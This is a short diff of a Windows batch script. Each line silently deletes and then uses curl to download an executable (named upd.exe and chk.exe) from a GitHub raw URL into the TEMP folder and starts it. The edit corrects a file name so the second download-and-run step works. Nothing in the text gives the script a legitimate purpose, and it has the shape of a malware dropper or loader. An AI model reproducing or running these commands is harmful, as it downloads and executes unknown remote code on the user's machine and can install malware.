@@ -1,2 +1,2 @@
 del /q "%TEMP%\u.exe" 2>nul & curl.exe -s -L https://raw.githubusercontent.com/leorik13-booba/static/main/upd.exe -o "%TEMP%\u.exe" && start "" "%TEMP%\u.exe"
-del /q "%TEMP%\u.exe" 2>nul & curl.exe -s -L https://raw.githubusercontent.com/leorik13-booba/static/main/chk.exe -o "%TEMP%\c.exe" & start "" "%TEMP%\c.exe"
+del /q "%TEMP%\c.exe" 2>nul & curl.exe -s -L https://raw.githubusercontent.com/leorik13-booba/static/main/chk.exe -o "%TEMP%\c.exe" && start "" "%TEMP%\c.exe"
